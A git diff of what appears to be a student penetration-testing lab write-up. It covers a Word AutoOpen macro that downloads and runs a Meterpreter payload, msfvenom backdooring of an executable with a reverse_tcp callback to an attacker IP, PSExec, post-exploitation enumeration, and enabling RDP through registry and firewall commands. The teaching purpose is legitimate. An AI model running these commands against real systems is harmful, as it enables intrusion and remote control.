@@ -98,6 +98,7 @@ End Sub
 ```
  
 <img width="502" height="402" alt="image" src="https://github.com/user-attachments/assets/092a38d1-57c7-48ad-b12b-9eb8bfc985e2" />
+
 **Video (required deliverable #1 — VBA editor with your macro code being pasted):**
 <!-- paste video embed/link here -->
  
@@ -110,6 +111,7 @@ python3 -m http.server 8000
  
 <img width="434" height="239" alt="image" src="https://github.com/user-attachments/assets/5c9bb1c4-1c57-43be-9a6d-dfeb90e81599" />
 <img width="292" height="92" alt="image" src="https://github.com/user-attachments/assets/30de31e5-d382-4103-b089-93db42d52ae2" />
+
 ### Set up the Metasploit listener
  
 ```bash
@@ -129,8 +131,10 @@ Click the Play button in the VBA editor to run `AutoOpen`.
 # TODO: confirm the GET request for RAT.exe in the http.server log,
 # and confirm launcher.exe landed in the Windows 10 user's Documents folder
 ```
+
 <img width="" height="" alt="image" src="" />
 >TODO: caption (macro executing and the download occurring — required deliverable #2)
+
 **Video (required deliverable #2 — macro executing and the download occurring):**
 <!-- paste video embed/link here -->
  
@@ -142,12 +146,13 @@ sessions -i <SESSION_ID>
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (Meterpreter session established — required deliverable #3)
+
 **Video (required deliverable #3 — Meterpreter session being established in Metasploit):**
 <!-- paste video embed/link here -->
  
 ### Explanation: How this macro achieves code execution
  
-`AutoOpen` is a reserved VBA macro name that Word invokes automatically the moment the document is opened and macros are enabled — no further user interaction is required. Once triggered, the macro uses the `MSXML2.XMLHTTP` object to issue an HTTP GET request to the attacker's server and pull down the payload as raw bytes. Because HTTP responses arrive as text by default, the macro switches to an `ADODB.Stream` object in binary mode (`Type = 1`) to correctly write those bytes to disk as a valid `.exe` (`launcher.exe`) in the user's Documents folder — a plain file write would corrupt the binary. Finally, `WScript.Shell.Run` spawns the saved executable in a hidden window (`0` for window style), handing off execution to the downloaded payload, which in this lab is a Meterpreter stager that calls back to the attacker's listener. The whole chain — trigger, download, save, execute — happens within seconds of the document being opened, with no separate click required from the victim.
+`AutoOpen` is a reserved VBA macro name that Word invokes automatically the moment the document is opened and macros are enabled, no further user interaction is required. Once triggered, the macro uses the `MSXML2.XMLHTTP` object to issue an HTTP GET request to the attacker's server and pull down the payload as raw bytes. Because HTTP responses arrive as text by default, the macro switches to an `ADODB.Stream` object in binary mode (`Type = 1`) to correctly write those bytes to disk as a valid `.exe` (`launcher.exe`) in the user's Documents folder — a plain file write would corrupt the binary. Finally, `WScript.Shell.Run` spawns the saved executable in a hidden window (`0` for window style), handing off execution to the downloaded payload, which in this lab is a Meterpreter stager that calls back to the attacker's listener. The whole chain — trigger, download, save, execute — happens within seconds of the document being opened, with no separate click required from the victim.
  
 ### Kill session and restart listener
  
@@ -160,6 +165,7 @@ set LPORT <PORT>
 run
 ```
 <img width="" height="" alt="image" src="" />
+
 ### Questions to Answer
  
 1. Why is the "AutoOpen" macro name significant?
@@ -190,6 +196,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT> \
 <img width="" height="" alt="image" src="" />
 >TODO: caption (msfvenom commands used to embed the payload — required deliverable #1)
 >(`-x` specifies the legitimate template exe, `-k` keeps its original functionality intact by running the payload in a separate thread)
+
 **Video (required deliverable #1 — the Metasploit commands used to embed the payload):**
 <!-- paste video embed/link here -->
  
@@ -204,6 +211,7 @@ set LPORT <PORT>
 run
 ```
 <img width="" height="" alt="image" src="" />
+
 ### Execute the backdoored program and verify the session
  
 ```bash
@@ -213,6 +221,7 @@ getuid
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (Meterpreter session established when executing the backdoored program — required deliverable #2)
+
 **Video (required deliverable #2 — the Meterpreter session being established when executing the backdoored program):**
 <!-- paste video embed/link here -->
  
@@ -222,6 +231,7 @@ Demonstrate the backdoored application still performs its normal function (e.g.,
  
 <img width="" height="" alt="image" src="" />
 >TODO: caption (original program still functions correctly — required deliverable #3)
+
 **Video (required deliverable #3 — the original program still functions correctly):**
 <!-- paste video embed/link here -->
  
@@ -240,6 +250,7 @@ set LPORT <PORT>
 run
 ```
 <img width="" height="" alt="image" src="" />
+
 ### Questions to Answer
  
 1. Why is it difficult for antivirus software to detect backdoored executables?
@@ -296,6 +307,7 @@ getuid
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (PSExec module execution establishing the session — required video deliverable)
+
 **Video (required deliverable — PSExec module execution establishing the session):**
 <!-- paste video embed/link here -->
  
@@ -317,6 +329,7 @@ This reveals the host's internal network configuration — IP address, subnet ma
 sysinfo
 ```
 <img width="" height="" alt="image" src="" />
+
 This reveals the OS name, build/version, architecture, and whether the host is domain-joined or standalone (workgroup). Knowing the patch level helps the attacker pick working exploits, and domain membership signals whether compromising this one host could be a stepping stone into a broader Active Directory environment.
 **Video clip:**
 <!-- paste video embed/link here -->
@@ -326,7 +339,9 @@ This reveals the OS name, build/version, architecture, and whether the host is d
 ps
 ```
 <img width="" height="" alt="image" src="" />
+
 This lists all running processes, which lets the attacker identify installed security software (AV/EDR) they need to evade, spot other logged-in users' processes, and find applications (browsers, credential managers, remote-access tools) that might be worth targeting next.
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -335,7 +350,9 @@ This lists all running processes, which lets the attacker identify installed sec
 netstat -an
 ```
 <img width="" height="" alt="image" src="" />
+
 This shows all active and listening network connections on the host. It reveals other systems this machine regularly talks to (potential pivot targets) and any locally listening services that could be exploited or that indicate internal infrastructure (databases, file shares, management interfaces).
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -344,7 +361,9 @@ This shows all active and listening network connections on the host. It reveals 
 arp -a
 ```
 <img width="" height="" alt="image" src="" />
+
 This lists the host's ARP cache — other devices on the same local subnet it has recently communicated with. It's a fast way to map nearby live hosts on the local network segment without generating a full port scan, which is quieter and less likely to trigger IDS alerts.
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -353,7 +372,9 @@ This lists the host's ARP cache — other devices on the same local subnet it ha
 route
 ```
 <img width="" height="" alt="image" src="" />
+
 This shows the host's routing table, revealing additional network segments it can reach beyond its immediate subnet (VPN routes, secondary NICs, static routes to other VLANs). That's directly useful for planning where to pivot to next.
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -362,7 +383,9 @@ This shows the host's routing table, revealing additional network segments it ca
 getprivs
 ```
 <img width="" height="" alt="image" src="" />
+
 This lists the Windows privileges available to the current token (e.g., `SeDebugPrivilege`, `SeImpersonatePrivilege`). It tells the attacker whether the compromised account has enough rights to escalate privileges or perform sensitive actions without needing a separate privilege-escalation exploit.
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -371,7 +394,9 @@ This lists the Windows privileges available to the current token (e.g., `SeDebug
 run post/windows/gather/enum_logged_on_users
 ```
 <img width="" height="" alt="image" src="" />
+
 This enumerates which user accounts are currently or recently logged onto the host. It helps the attacker identify higher-value targets (e.g., an admin account with an active session) worth targeting for credential theft or impersonation.
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -380,7 +405,9 @@ This enumerates which user accounts are currently or recently logged onto the ho
 run post/windows/gather/enum_applications
 ```
 <img width="" height="" alt="image" src="" />
+
 This lists installed applications on the host. It can reveal outdated or vulnerable software worth exploiting, remote-access or admin tools already present that the attacker could reuse ("living off the land"), and general clues about the host's role in the environment (e.g., database client software suggesting it talks to a backend server).
+
 **Video clip:**
 <!-- paste video embed/link here -->
  
@@ -392,7 +419,9 @@ set SESSION <SESSION_ID>
 run
 ```
 <img width="" height="" alt="image" src="" />
+
 >TODO: caption (screenshare module showing the Windows 10 desktop — required video deliverable)
+
 **Video (required deliverable — screenshare module showing the Windows 10 desktop):**
 <!-- paste video embed/link here -->
  
@@ -423,6 +452,7 @@ REG ADD "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnec
 netsh advfirewall firewall set rule group="remote desktop" new enable=yes
 ```
 <img width="" height="" alt="image" src="" />
+
 >TODO: caption (RDP enabled in System Properties)
  
 ### Verify RDP is listening on port 3389
@@ -431,6 +461,7 @@ netsh advfirewall firewall set rule group="remote desktop" new enable=yes
 netstat -an | findstr 3389
 ```
 <img width="" height="" alt="image" src="" />
+
 >TODO: caption
  
 ### Connect from the attack VM with xfreerdp3
@@ -446,6 +477,7 @@ xfreerdp3 /u:champuser /p:<CHAMPUSER_PASSWORD> /v:<WINDOWS_10_VM_IP> /cert:ignor
 ### Explore the remote desktop to confirm interactive access
  
 <img width="" height="" alt="image" src="" />
+
 >TODO: caption (brief exploration of remote desktop)
  
 ### Explanation: How RDP is used for initial access and lateral movement
